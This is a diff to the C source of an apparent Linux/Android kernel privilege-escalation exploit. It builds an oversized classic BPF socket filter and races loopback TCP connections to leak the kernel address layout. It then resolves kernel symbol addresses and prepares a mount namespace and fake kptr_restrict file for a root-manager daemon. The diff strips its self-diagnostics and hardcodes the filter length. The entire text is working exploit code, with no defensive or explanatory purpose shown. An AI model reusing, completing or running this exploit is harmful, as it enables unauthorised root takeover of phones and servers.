@@ -92,7 +92,6 @@ static struct cve143204_profile g_prof;
 #define HOT_INSNS              4082U
 #define PAY_OFFSETS_INSNS      3900U
 #define HOT_X_DIVS             95U
-#define HOT_MIN_INSNS          512U
 #define LOST_LEN               96U
 #define OOO_LEN                64U
 #define PIPE_FILL_LEN          8193U
@@ -224,26 +223,16 @@ static struct sock_filter insn(uint16_t code, uint8_t jt, uint8_t jf,
 
 /* ---------------------------------------------------------- socket utils */
 
-/* 实际采用的 hot filter 指令数：开跑自检探出来的（pick_hot_insns），0 = 还没探。 */
-static unsigned int g_hot_insns;
-
-static int attach_filter_n(int fd, const struct sock_filter *prog,
-                           unsigned int len)
+static int attach_filter(int fd, const struct sock_filter *prog)
 {
     struct sock_fprog fp = {
-        .len = (unsigned short)len,
+        .len = BPF_MAXINSNS,
         .filter = (struct sock_filter *)(uintptr_t)prog,
     };
 
     return setsockopt(fd, SOL_SOCKET, SO_ATTACH_FILTER, &fp, sizeof(fp)) == 0
                ? 0
                : errno;
-}
-
-static int attach_filter(int fd, const struct sock_filter *prog)
-{
-    return attach_filter_n(fd, prog,
-                           g_hot_insns != 0U ? g_hot_insns : BPF_MAXINSNS);
 }
 
 static int detach_filter(int fd)
@@ -254,157 +243,6 @@ static int detach_filter(int fd)
                       sizeof(zero)) == 0
                ? 0
                : errno;
-}
-
-/*
- * 9.684（ExtractKit）: 建连与挂过滤器的每一步都记下名字。失败时只打 strerror
- * 分不清是「socket 建不出来」还是「4096 指令的 classic BPF 挂不上」，而本机
- * （6.6.118）Stage A 384 组全部 ENOMEM。开跑前先做一次自检，把这两条分开。
- */
-static const char *g_step = "?";
-static unsigned int g_aux_fail;
-static int g_last_aux_err;
-#define AUX_FAIL_LIMIT 16U
-
-static long read_long_file(const char *path)
-{
-    char buf[64];
-    FILE *f = fopen(path, "r");
-    long v;
-
-    if (f == NULL)
-        return -1;
-    if (fgets(buf, sizeof(buf), f) == NULL) {
-        fclose(f);
-        return -1;
-    }
-    fclose(f);
-    v = strtol(buf, NULL, 10);
-    return v;
-}
-
-static long rlim_cur(int res)
-{
-    struct rlimit rl;
-
-    return getrlimit(res, &rl) == 0 ? (long)rl.rlim_cur : -1;
-}
-
-static long rlim_max(int res)
-{
-    struct rlimit rl;
-
-    return getrlimit(res, &rl) == 0 ? (long)rl.rlim_max : -1;
-}
-
-static void probe_cgroup(void)
-{
-    char buf[256], *path = NULL;
-    FILE *f = fopen("/proc/self/cgroup", "r");
-
-    if (f == NULL) {
-        printf("[*] cgroup: unreadable\n");
-        return;
-    }
-    while (fgets(buf, sizeof(buf), f) != NULL) {
-        char *nl = strchr(buf, '\n');
-        char *sep = strstr(buf, "::");
-
-        if (nl != NULL)
-            *nl = 0;
-        printf("[*] cgroup: %s\n", buf);
-        if (path == NULL && sep != NULL)
-            path = strdup(sep + 2);
-    }
-    fclose(f);
-    if (path != NULL) {
-        char p[512];
-
-        snprintf(p, sizeof(p), "/sys/fs/cgroup%s/memory.current", path);
-        printf("[*] mem current=%ld", read_long_file(p));
-        snprintf(p, sizeof(p), "/sys/fs/cgroup%s/memory.max", path);
-        printf(" max=%ld\n", read_long_file(p));
-        free(path);
-    }
-    /* Android 的 memcg 在 cgroup v1 的 /dev/memcg 上，v2 里看不到 memory 控制器。 */
-    {
-        char p[512];
-
-        snprintf(p, sizeof(p),
-                 "/dev/memcg/apps/uid_%d/pid_%d/memory.usage_in_bytes",
-                 (int)getuid(), (int)getpid());
-        printf("[*] memcg apps usage=%ld", read_long_file(p));
-        snprintf(p, sizeof(p),
-                 "/dev/memcg/apps/uid_%d/pid_%d/memory.limit_in_bytes",
-                 (int)getuid(), (int)getpid());
-        printf(" limit=%ld", read_long_file(p));
-        printf(" system_usage=%ld\n",
-               read_long_file("/dev/memcg/system/memory.usage_in_bytes"));
-    }
-}
-
-
-static unsigned int g_filter_cap;
-
-static void probe_env(void)
-{
-    static struct sock_filter ret1[1] = { { BPF_RET | BPF_K, 0, 0, 0xffffffffU } };
-    long before, hard, after;
-    struct rlimit rl;
-    int fd, e_af = 0, e_ret1 = 0;
-
-    /* BPF 程序按页计入 memcg / memlock。9.684 真机读数：memlock 软上限 64 KiB、
-     * 「2K 条能挂、4K 条 ENOMEM」。开跑前先把软上限抬到硬上限，再看还能挂多长。 */
-    before = rlim_cur(RLIMIT_MEMLOCK);
-    hard = rlim_max(RLIMIT_MEMLOCK);
-    if (getrlimit(RLIMIT_MEMLOCK, &rl) == 0) {
-        rl.rlim_cur = rl.rlim_max;
-        (void)setrlimit(RLIMIT_MEMLOCK, &rl);
-    }
-    after = rlim_cur(RLIMIT_MEMLOCK);
-    printf("[*] memlock before=%ld max=%ld after=%ld\n", before, hard, after);
-
-    fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
-    if (fd < 0) {
-        e_af = errno;
-    } else {
-        e_ret1 = attach_filter_n(fd, ret1, 1);
-        close(fd);
-    }
-    /* 9.686（ExtractKit）：单 socket 能挂多长的 classic BPF，闸不是 RLIMIT_MEMLOCK
-     * 而是 net.core.optmem_max —— 6.6 的 __sk_attach_prog 算 fsize = len*8 + 80，
-     * 与 sysctl_optmem_max 比较后返回 ENOMEM（本机 20480 ⇒ 上限 2550 条）。
-     * 9.685 的阶梯探测每个失败档都会先向 memlock 计入再经 RCU 释放，把后续探测
-     * 全污染，真机上因此只挑到 512 条。这里只按 optmem 算上限，探测统一交给
-     * pick_hot_insns()（成对挂载，见下）。 */
-    {
-        long optmem = read_long_file("/proc/sys/net/core/optmem_max");
-        long cap = BPF_MAXINSNS;
-
-        /* __sk_attach_prog 的两道检查都拿 len*8+80 与 optmem_max 比，第二道是
-         * sk_omem_alloc + fsize >= optmem_max（b.hs），全新 socket 上
-         * sk_omem_alloc 为 0，所以 8n+80 必须严格小于上限（2549 而非 2550）。 */
-        if (optmem > 88) {
-            cap = (optmem - 80) / 8 - 1;
-            if (cap > (long)BPF_MAXINSNS)
-                cap = BPF_MAXINSNS;
-            if (cap < (long)HOT_MIN_INSNS)
-                cap = HOT_MIN_INSNS;
-        }
-        g_filter_cap = (unsigned int)cap;
-        printf("[*] probe af_inet=%d filter1=%d filter_cap=%u optmem=%ld"
-               " memlock=%ld\n",
-               e_af, e_ret1, g_filter_cap, optmem, rlim_cur(RLIMIT_MEMLOCK));
-    }
-    printf("[*] limits nofile=%ld as=%ld memlock=%ld nproc=%ld optmem=%ld"
-           " rmem_max=%ld somaxconn=%ld jit_limit=%ld\n",
-           rlim_cur(RLIMIT_NOFILE), rlim_cur(RLIMIT_AS),
-           rlim_cur(RLIMIT_MEMLOCK), rlim_cur(RLIMIT_NPROC),
-           read_long_file("/proc/sys/net/core/optmem_max"),
-           read_long_file("/proc/sys/net/core/rmem_max"),
-           read_long_file("/proc/sys/net/core/somaxconn"),
-           read_long_file("/proc/sys/net/core/bpf_jit_limit"));
-    probe_cgroup();
 }
 
 static int send_exact_once(int fd, const void *data, size_t len)
@@ -511,26 +349,18 @@ static int make_v4_listener(struct sockaddr_in *out)
     socklen_t len = sizeof(addr);
     int fd, one = 1;
 
-    g_step = "v4.socket";
     fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     if (fd < 0)
         return -errno;
-    g_step = "v4.reuseaddr";
-    if (setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one)) != 0)
-        goto fail;
-    g_step = "v4.nodelay";
-    if (setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one)) != 0)
+    if (setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one)) != 0 ||
+        setsockopt(fd, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one)) != 0)
         goto fail;
     memset(&addr, 0, sizeof(addr));
     addr.sin_family = AF_INET;
     addr.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
-    g_step = "v4.bind";
-    if (bind(fd, (struct sockaddr *)&addr, sizeof(addr)) != 0)
+    if (bind(fd, (struct sockaddr *)&addr, sizeof(addr)) != 0 ||
+        listen(fd, 64) != 0)
         goto fail;
-    g_step = "v4.listen";
-    if (listen(fd, 64) != 0)
-        goto fail;
-    g_step = "v4.getsockname";
     if (getsockname(fd, (struct sockaddr *)out, &len) != 0)
         goto fail;
     return fd;
@@ -558,33 +388,27 @@ static int make_aux_pair(const struct sock_filter *filter, struct tcp_pair *p)
     listener = make_v4_listener(&addr);
     if (listener < 0)
         return -listener;
-    g_step = "aux.tx.socket";
     p->tx = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     if (p->tx < 0) {
         err = errno;
         goto fail;
     }
-    g_step = "aux.tx.nodelay";
     err = set_int_opt(p->tx, IPPROTO_TCP, TCP_NODELAY, 1);
     if (err)
         goto fail;
-    g_step = "aux.tx.connect";
     err = connect_wait(p->tx, (struct sockaddr *)&addr, sizeof(addr),
                        after_ms(CONNECT_TIMEOUT_MS));
     if (err)
         goto fail;
-    g_step = "aux.tx.accept";
     accepted = accept_wait(listener, after_ms(CONNECT_TIMEOUT_MS));
     if (accepted < 0) {
         err = -accepted;
         goto fail;
     }
     p->rx = accepted;
-    g_step = "aux.rx.nodelay";
     err = set_int_opt(p->rx, IPPROTO_TCP, TCP_NODELAY, 1);
     if (err)
         goto fail;
-    g_step = "aux.rx.filter";
     err = attach_filter(p->rx, filter);
     if (err)
         goto fail;
@@ -775,16 +599,12 @@ static void close_pipes(int (*pipes)[2], unsigned int made)
 
 /* ------------------------------------------------------------ hot filter */
 
-static struct sock_filter *build_hot_filter(unsigned int x_divs,
-                                            unsigned int total)
+static struct sock_filter *build_hot_filter(unsigned int x_divs)
 {
-    struct sock_filter *p;
+    struct sock_filter *p = calloc(BPF_MAXINSNS, sizeof(*p));
     size_t i = 0, jump_over_hot, classifier;
-    unsigned int hot, fixed, pay, rest, k;
+    unsigned int remaining, k;
 
-    if (total < HOT_MIN_INSNS || total > BPF_MAXINSNS)
-        return NULL;
-    p = calloc(total, sizeof(*p));
     if (!p)
         return NULL;
     /* X = TCP payload offset (data offset field >> 4 << 2) */
@@ -798,28 +618,21 @@ static struct sock_filter *build_hot_filter(unsigned int x_divs,
     p[i++] = insn(BPF_LD | BPF_B | BPF_IND, 0, 0, 0);
     p[i++] = insn(BPF_JMP | BPF_JEQ | BPF_K, 1, 0, (uint32_t)'P');
     jump_over_hot = i++;
-    /* 热区 = 总长 - 9 条头部 - 2 条尾部（LSH/RET）- 4 条分类器。
-     * 4K 时 pay=3900 / div=95 / mod=84，与上游常量逐条一致；更短时按比例缩。 */
-    hot = total - 15U;
-    fixed = 1U + (x_divs != 0U ? 1U + x_divs : 0U);
-    rest = (unsigned int)(((unsigned long long)hot * 84ULL) / 4081ULL);
-    if (rest < 1U)
-        rest = 1U;
-    if (hot <= fixed + rest) {
-        free(p);
-        return NULL;
-    }
-    pay = hot - fixed - rest;
-    for (k = 0; k < pay; k++)
+    remaining = HOT_INSNS - 1U;
+    for (k = 0; k < PAY_OFFSETS_INSNS; k++)
         p[i++] = insn(BPF_LD | BPF_W | BPF_ABS, 0, 0,
                       SKF_AD_OFF + SKF_AD_PAY_OFFSET);
+    remaining -= PAY_OFFSETS_INSNS;
     p[i++] = insn(BPF_LD | BPF_B | BPF_IND, 0, 0, 0);
+    remaining--;
     if (x_divs != 0U) {
         p[i++] = insn(BPF_LDX | BPF_IMM, 0, 0, 1);
+        remaining--;
         for (k = 0; k < x_divs; k++)
             p[i++] = insn(BPF_ALU | BPF_DIV | BPF_X, 0, 0, 0);
+        remaining -= x_divs;
     }
-    for (k = 0; k < rest; k++)
+    for (k = 0; k < remaining; k++)
         p[i++] = insn(BPF_ALU | BPF_MOD | BPF_K, 0, 0, UINT32_MAX);
     p[i++] = insn(BPF_ALU | BPF_LSH | BPF_K, 0, 0, 16);
     p[i++] = insn(BPF_RET | BPF_A, 0, 0, 0);
@@ -837,118 +650,11 @@ static struct sock_filter *build_hot_filter(unsigned int x_divs,
     p[i++] = insn(BPF_JMP | BPF_JEQ | BPF_K, 0, 1, (uint32_t)'L');
     p[i++] = insn(BPF_RET | BPF_K, 0, 0, 0);
     p[i++] = insn(BPF_RET | BPF_K, 0, 0, UINT32_MAX);
-    if (i != total) {
+    if (i != BPF_MAXINSNS) {
         free(p);
         return NULL;
     }
     return p;
-}
-
-/* 一次探测：把同一个 prog 挂到两个 socket 上。Stage A 每轮要挂 victim listener
- * 与辅助 rx 各一次（uar.c 的 make_aux_pair / make_victim），两个内核 prog 共享
- * 同一份 RLIMIT_MEMLOCK（本机软硬都是 64 KiB），只探一个 socket 会高估能力。 */
-static int probe_pair(struct sock_filter *prog, unsigned int n)
-{
-    int fd[2] = { -1, -1 };
-    int err = 0, i;
-
-    for (i = 0; i < 2 && err == 0; i++) {
-        fd[i] = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
-        if (fd[i] < 0)
-            err = errno;
-        else
-            err = attach_filter_n(fd[i], prog, n);
-    }
-    for (i = 0; i < 2; i++)
-        if (fd[i] >= 0)
-            close(fd[i]);
-    return err;
-}
-
-/* 用真实指令形态探测「本机还能挂多长的 hot filter」：合成的 ADD 序列与真实的
- * 包读取 + 取模序列在 JIT 后大小不同，只有用真过滤器试才作数。
- * 环境变量 UAR_FILTER_INSNS 强制长度、UAR_FILTER_SLEEP_MS 调整冷却（调试用）。 */
-static unsigned int pick_hot_insns(unsigned int x_divs)
-{
-    const char *env = getenv("UAR_FILTER_INSNS");
-    const char *env_ms = getenv("UAR_FILTER_SLEEP_MS");
-    static const unsigned int frac_num[5] = { 1, 3, 1, 1, 1 };
-    static const unsigned int frac_den[5] = { 1, 4, 2, 3, 4 };
-    unsigned int cand[8];
-    unsigned int ncand = 0, want = 0, i, k;
-    unsigned int cap = g_filter_cap != 0U ? g_filter_cap : BPF_MAXINSNS;
-    unsigned int sleep_ms = 1500;
-
-    if (env != NULL) {
-        long v = strtol(env, NULL, 10);
-
-        if (v >= (long)HOT_MIN_INSNS && v <= (long)BPF_MAXINSNS)
-            want = (unsigned int)v;
-    }
-    if (env_ms != NULL) {
-        long v = strtol(env_ms, NULL, 10);
-
-        if (v >= 50 && v <= 10000)
-            sleep_ms = (unsigned int)v;
-    }
-    /* 候选从 optmem 上限往下取：上限档本身几乎必然 ENOMEM（8n+80 贴着
-     * optmem_max），但它能立刻告诉我们「这台机最多就这么长」。 */
-    for (i = 0; i < 5U; i++) {
-        unsigned int n = (unsigned int)(((unsigned long long)cap *
-                                        frac_num[i]) /
-                                       frac_den[i]);
-        unsigned int j;
-        bool dup = false;
-
-        if (n > BPF_MAXINSNS)
-            n = BPF_MAXINSNS;
-        if (n < HOT_MIN_INSNS)
-            n = HOT_MIN_INSNS;
-        for (j = 0; j < ncand; j++)
-            if (cand[j] == n)
-                dup = true;
-        if (!dup)
-            cand[ncand++] = n;
-    }
-    /* 程序按页计入 memlock、释放走 RCU：先让前面的额度落下去再挑。 */
-    usleep(300000);
-    for (i = 0; i < ncand; i++) {
-        unsigned int n = want != 0U ? want : cand[i];
-        struct sock_filter *prog;
-        int attempt, err = 0;
-
-        prog = build_hot_filter(x_divs, n);
-        if (prog == NULL) {
-            printf("[!] build_hot_filter rejected insns=%u\n", n);
-            fflush(stdout);
-            continue;
-        }
-        /* 同一长度试两次：第一次失败若只是上一个 prog 还没被 RCU 放掉，
-         * 冷却后第二次会成功；两次都失败才说明这个长度真的挂不上。 */
-        for (attempt = 0; attempt < 2; attempt++) {
-            err = probe_pair(prog, n);
-            printf("[*] hot filter try insns=%u err=%d pair=1 attempt=%d\n", n,
-                   err, attempt + 1);
-            fflush(stdout);
-            if (err == 0)
-                break;
-            if (attempt == 0)
-                usleep((useconds_t)sleep_ms * 1000U);
-        }
-        free(prog);
-        if (err == 0) {
-            /* 探测用的两个 prog 也要 RCU 回收，否则第一轮真挂载就 ENOMEM。 */
-            usleep((useconds_t)sleep_ms * 1000U);
-            return n;
-        }
-        if (want != 0U)
-            break;
-        usleep((useconds_t)sleep_ms * 1000U);
-    }
-    printf("[!] no attachable hot filter length (cap=%u memlock=%ld)\n", cap,
-           rlim_cur(RLIMIT_MEMLOCK));
-    fflush(stdout);
-    return 0;
 }
 
 /* -------------------------------------------------------------- the race */
@@ -1241,36 +947,6 @@ out:
     return NULL;
 }
 
-/* 9.683（ExtractKit）: 门禁取证。384 组静默失败时无法判断卡在哪一道门，这里每组
- * 失败打一行原因码：前 GATE_LOG_HEAD 组全打，之后每 32 组打一次。只写 stderr，
- * 不参与任何判定。 */
-static unsigned int g_gate_misses, g_gate_usable;
-static unsigned int g_leak_tries, g_leak_err, g_leak_nohazard;
-#define GATE_LOG_HEAD 8U
-static void gate_log(unsigned int attempt, int err, bool morphed,
-                     bool candidate_gate, bool usable_gate, bool root_gate,
-                     bool connected, unsigned int ooo, unsigned int ooo_after,
-                     unsigned int rmem, unsigned int backlog, int post_err,
-                     int mem_err, bool v_done, bool infl_sampled,
-                     bool infl_at_v, bool l_before_v)
-{
-    unsigned int n = g_gate_misses++;
-
-    if (usable_gate)
-        g_gate_usable++;
-
-    if (n >= GATE_LOG_HEAD && (n & 31U) != 0)
-        return;
-    fprintf(stderr,
-            "[!] gate a=%u err=%d morph=%d cand=%d usable=%d root=%d conn=%d "
-            "ooo=%u/%u rmem=%u bl=%u post_err=%d mem_err=%d vdone=%d "
-            "infl=%d/%d lbv=%d miss=%u\n",
-            attempt, err, morphed ? 1 : 0, candidate_gate ? 1 : 0,
-            usable_gate ? 1 : 0, root_gate ? 1 : 0, connected ? 1 : 0, ooo,
-            ooo_after, rmem, backlog, post_err, mem_err, v_done ? 1 : 0,
-            infl_sampled ? 1 : 0, infl_at_v ? 1 : 0, l_before_v ? 1 : 0, n);
-}
-
 static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter,
                     int old_cpu, int morph_cpu, int v_cpu, int q_cpu,
                     struct race_result *res)
@@ -1296,15 +972,12 @@ static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter
         bool old_started = false, v_started = false, q_started = false;
         bool v_joined = false, q_joined = false, old_joined = false;
         bool morphed = false, lanes_done = false;
-        bool candidate_gate = false, usable_gate = false;
-        bool root_gate = false, connected = false;
+        bool candidate_gate, usable_gate, root_gate, connected;
         uint16_t vport = (uint16_t)(BASE_PORT + cfg->port_offset +
                                     attempt - 1U);
         uint16_t qport = (uint16_t)(BASE_PORT + PORT_GAP +
                                     cfg->port_offset + attempt - 1U);
 
-        memset(&vl, 0, sizeof(vl));
-        memset(&ql, 0, sizeof(ql));
         memset(&unspec, 0, sizeof(unspec));
         unspec.sa_family = AF_UNSPEC;
         if (pin_cpu(morph_cpu) != 0)
@@ -1331,6 +1004,8 @@ static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter
         atomic_init(&old.armed, 0);
         atomic_init(&old.done, 0);
         atomic_init(&old.error, 0);
+        memset(&vl, 0, sizeof(vl));
+        memset(&ql, 0, sizeof(ql));
         atomic_init(&vl.ready, 0);
         atomic_init(&vl.go, 0);
         atomic_init(&vl.cancel, 0);
@@ -1466,10 +1141,6 @@ static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter
         return 0;
 
 round_done:
-        gate_log(attempt, err, morphed, candidate_gate, usable_gate, root_gate,
-                 connected, ooo, ooo_after, rmem, backlog, post_err, mem_err,
-                 ql.v_done, ql.peer_inflight_sampled, ql.peer_inflight_at_v,
-                 ql.l_before_v);
         if (v_started && !v_joined) {
             atomic_store_explicit(&vl.cancel, 1, memory_order_release);
             atomic_store_explicit(&vl.go, 1, memory_order_release);
@@ -1674,20 +1345,15 @@ static bool run_leak_stage(struct leak_stage *st, unsigned int stage_index,
     atomic_init(&st->arg.release, 0);
     atomic_init(&st->arg.error, 0);
 
-    g_leak_tries++;
     cfg.attempts = 1;
     cfg.delay_us = leak_delay_us[stage_index % LEAK_MAX_STAGES];
     cfg.port_offset = (uint16_t)((stage_index & 0x3ffU) * 32U);
 
     err = make_aux_pair(filter, &st->aux);
     if (err) {
-        g_last_aux_err = err;
-        g_aux_fail++;
-        fprintf(stderr, "[!] leak aux pair: %s: %s (errno=%d)\n", g_step,
-                strerror(err), err);
+        fprintf(stderr, "[!] leak aux pair: %s\n", strerror(err));
         return false;
     }
-    g_aux_fail = 0;
     t_err = pthread_create(&st->aux_tid, NULL, aux_thread, &st->arg);
     if (t_err) {
         fprintf(stderr, "[!] aux thread: %s\n", strerror(t_err));
@@ -1711,16 +1377,10 @@ static bool run_leak_stage(struct leak_stage *st, unsigned int stage_index,
     err = run_race(&cfg, filter, old_cpu, morph_cpu, v_cpu, q_cpu,
                    &st->race);
     if (err) {
-        if (g_leak_err < GATE_LOG_HEAD || (g_leak_err & 31U) == 0)
-            fprintf(stderr, "[!] leak race err=%d a=%u\n", err, stage_index);
-        g_leak_err++;
         cleanup_leak_miss(st);
         return false;
     }
     if (!st->race.hazardous) {
-        if (g_leak_nohazard < GATE_LOG_HEAD || (g_leak_nohazard & 31U) == 0)
-            fprintf(stderr, "[!] leak race no hazard a=%u\n", stage_index);
-        g_leak_nohazard++;
         cleanup_leak_miss(st);
         return false;
     }
@@ -2018,25 +1678,12 @@ int main(int argc, char **argv)
     cpus[3] = old_cpu;
     printf("[*] cpus old=%d morph=%d v=%d q=%d\n", old_cpu, morph_cpu, v_cpu,
            q_cpu);
-    probe_env();
-    g_hot_insns = pick_hot_insns(HOT_X_DIVS);
-    if (g_hot_insns == 0U) {
-        fprintf(stderr, "[-] no attachable hot filter length\n");
-        printf("FILTER_FAIL\n");
-        fflush(stdout);
-        for (;;)
-            pause();
-    }
-    printf("[*] hot filter insns=%u (max %u)\n", g_hot_insns, BPF_MAXINSNS);
-    filter = build_hot_filter(HOT_X_DIVS, g_hot_insns);
+    filter = build_hot_filter(HOT_X_DIVS);
     if (!filter) {
         fprintf(stderr, "[-] filter build failed\n");
-        printf("FILTER_FAIL\n");
-        fflush(stdout);
-        for (;;)
-            pause();
+        return 1;
     }
-    if (getenv("UAR_POST_SH") == NULL && resolve_manager() != 0)
+    if (resolve_manager() != 0)
         sb_log("[*] manager resolve failed pkg=%s\n", g_mgr_pkg);
 
     /* Stage A: KASLR leak — sweep the timing knobs over all 4 CPU
@@ -2050,21 +1697,7 @@ int main(int argc, char **argv)
         static const uint64_t sweep_qlags[4] = { 0, 2000, 10000, 50000 };
         static const uint64_t sweep_vlags[3] = { 0, 2000, 20000 };
 
-    /* 9.683（ExtractKit）: UAR_LEAK_SWEEP_MAX 可缩短横扫，用于在真机上快速
-     * 区分「门禁全灭」与「时序未收敛」；默认仍是完整 384 组。 */
-    unsigned int sweep_max = 384U;
-    {
-        const char *sm = getenv("UAR_LEAK_SWEEP_MAX");
-        long sv = sm != NULL && *sm != 0 ? strtol(sm, NULL, 10) : 0;
-
-        if (sv > 0 && sv < (long)sweep_max)
-            sweep_max = (unsigned int)sv;
-    }
-
-    printf("[*] leak schedule: 16 delays x 5 leads x 4 qlags x 3 vlags x 4"
-           " cpu rotations, max=%u, filter=%u insns\n",
-           sweep_max, g_hot_insns);
-    for (i = 0; i < sweep_max && !stopping(); i++) {
+    for (i = 0; i < 384U && !stopping(); i++) {
         int oc = old_cpu, mc = morph_cpu, vc = v_cpu, qc = q_cpu;
         int rot = i & 3;
         unsigned int tidx = (i * 97U) % 960U;
@@ -2090,9 +1723,9 @@ int main(int argc, char **argv)
             qc = v_cpu;
         }
         if ((i & 31U) == 0)
-            printf("[*] leak sweep %u/%u (delay=%u lead=%" PRIu64
+            printf("[*] leak sweep %u (delay=%u lead=%" PRIu64
                    " qlag=%" PRIu64 " vlag=%" PRIu64 ")\n",
-                   i, sweep_max, delay, lead, qlag, vlag);
+                   i, delay, lead, qlag, vlag);
         if (run_leak_stage(&lst, i,
                            &(struct race_cfg){
                                .delay_us = delay,
@@ -2105,20 +1738,7 @@ int main(int argc, char **argv)
             leaked = true;
             break;
         }
-        /* 9.684（ExtractKit）: 建连前置失败是确定性的，连续 16 组都建不出来
-         * 就没必要把 384 组跑完，直接收敛成一条结论。 */
-        if (g_aux_fail >= AUX_FAIL_LIMIT) {
-            printf("[!] aux pair failing at %s (errno=%d, %u in a row);"
-                   " stop sweep after %u tries\n",
-                   g_step, g_last_aux_err, g_aux_fail, i + 1U);
-            break;
-        }
     }
-    if (!leaked)
-        printf("[!] leak sweep exhausted: tries=%u race_err=%u no_hazard=%u "
-               "max=%u gate_miss=%u usable=%u\n",
-               g_leak_tries, g_leak_err, g_leak_nohazard, sweep_max,
-               g_gate_misses, g_gate_usable);
     }
     if (!leaked) {
         printf("LEAK_FAIL\n");
@@ -2259,7 +1879,7 @@ int main(int argc, char **argv)
      * (clearing the 64-bit funcs pointer needs an atomic 64-bit store;
      * two 32-bit subtracts leave a wild pointer that every syscall
      * exit would dereference, so it is only observed here). */
-    if (g_prof.phle_kobj_delta) {
+    {
         uint64_t tpa = g_prof.sym_tracepoint_sys_exit + slide +
                        g_prof.tracepoint_funcs_off;
         uint64_t tpv = 0, fv = 0;
@@ -2454,35 +2074,33 @@ int main(int argc, char **argv)
             }
         }
 
-        if (getenv("UAR_POST_SH") == NULL) {
-            /* Private mount ns: live kallsyms view (link + slide) and a
-             * writable kptr_restrict dummy for the stock ksud. */
-            if (build_live_kallsyms(slide) != 0) {
-                sb_log("VIEW_FAIL ksyms build\n");
-                for (;;)
-                    pause();
-            }
-            {
-                int fd = open(KPTR_DUMMY_PATH, O_WRONLY | O_CREAT | O_TRUNC,
-                              0644);
-    
-                if (fd >= 0) {
-                    (void)!write(fd, "2", 1);
-                    close(fd);
-                }
-            }
-            if (setup_view_ns() != 0) {
-                sb_log("VIEW_FAIL ns\n");
-                for (;;)
-                    pause();
-            }
-            if (!g_ksud_path[0]) {
-                sb_log("VIEW_FAIL no ksud\n");
-                for (;;)
-                    pause();
-            }
-            sb_log("[*] manager=%s ksud=%s\n", g_mgr_pkg, g_ksud_path);
+        /* Private mount ns: live kallsyms view (link + slide) and a
+         * writable kptr_restrict dummy for the stock ksud. */
+        if (build_live_kallsyms(slide) != 0) {
+            sb_log("VIEW_FAIL ksyms build\n");
+            for (;;)
+                pause();
         }
+        {
+            int fd = open(KPTR_DUMMY_PATH, O_WRONLY | O_CREAT | O_TRUNC,
+                          0644);
+
+            if (fd >= 0) {
+                (void)!write(fd, "2", 1);
+                close(fd);
+            }
+        }
+        if (setup_view_ns() != 0) {
+            sb_log("VIEW_FAIL ns\n");
+            for (;;)
+                pause();
+        }
+        if (!g_ksud_path[0]) {
+            sb_log("VIEW_FAIL no ksud\n");
+            for (;;)
+                pause();
+        }
+        sb_log("[*] manager=%s ksud=%s\n", g_mgr_pkg, g_ksud_path);
         sb_log("[*] exec caps probe:\n");
         dump_cmd("  ex| ", "id; grep -E '^(Uid|Gid|Cap)' /proc/self/status");
         {
